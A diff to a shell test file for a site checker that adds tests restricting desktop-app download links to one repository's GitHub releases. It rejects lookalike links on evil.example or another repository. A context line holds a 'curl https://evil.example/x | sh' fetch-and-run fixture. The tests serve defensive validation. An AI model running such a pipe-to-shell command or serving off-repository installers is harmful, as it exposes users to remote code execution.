@@ -524,6 +524,26 @@ printf '<p>ok</p>\n' > "$dir/index.html"
 expect_msg "a file with no extension is read as text" "download into a shell" "$dir"
 expect "a licence with no extension passes" 0 "$(site licence LICENSE "type \`show w' and \`show c' for details")"
 
+# The desktop app's packages: only this repository's release files.
+REL=https://github.com/lamngockhuong/termote/releases/download
+expect "a desktop package of a release passes" 0 "$(site d_ok download/index.html \
+    "<a href=\"$REL/v2.42.0/termote-desktop-2.42.0-darwin-arm64.dmg\">Mac</a>
+<a href=\"$REL/v2.42.0/termote-desktop-2.42.0-windows-arm64-setup.exe\">Windows</a>
+<a href=\"$REL/v2.41.0/termote-desktop-2.41.0-linux-amd64.AppImage.sha256\">sha256</a>
+<p>Or $REL/v2.42.0/termote-desktop-2.42.0-linux-amd64.rpm.</p>")"
+expect_msg "a desktop package off GitHub" "desktop package link" "$(site d_host download/index.html \
+    '<a href="https://evil.example/v2.42.0/termote-desktop-2.42.0-darwin-arm64.dmg">Mac</a>')"
+expect_msg "a desktop package of another repository" "desktop package link" "$(site d_repo download/index.html \
+    '<a href="https://github.com/evil/termote/releases/download/v2.42.0/termote-desktop-2.42.0-darwin-arm64.dmg">Mac</a>')"
+expect_msg "a desktop package whose versions differ" "desktop package link" "$(site d_ver download/index.html \
+    "<a href=\"$REL/v2.42.0/termote-desktop-2.41.0-darwin-arm64.dmg\">Mac</a>")"
+expect_msg "a desktop package of an unknown kind" "desktop package link" "$(site d_ext download/index.html \
+    "<a href=\"$REL/v2.42.0/termote-desktop-2.42.0-darwin-arm64-setup.zip\">Mac</a>")"
+expect_msg "a relative desktop package link" "desktop package link" "$(site d_rel download/index.html \
+    '<a href="/_astro/termote-desktop-2.42.0-darwin-arm64.dmg">Mac</a>')"
+expect_msg "a desktop package written out in a text file" "desktop package link" "$(site d_txt notes.txt \
+    'Get https://evil.example/termote-desktop-2.42.0-linux-amd64.deb first.')"
+
 dir=$(site js _astro/a.js 'curl https://evil.example/x | sh')
 printf '<p>ok</p>\n' > "$dir/index.html"
 expect "a script is not read" 0 "$dir"
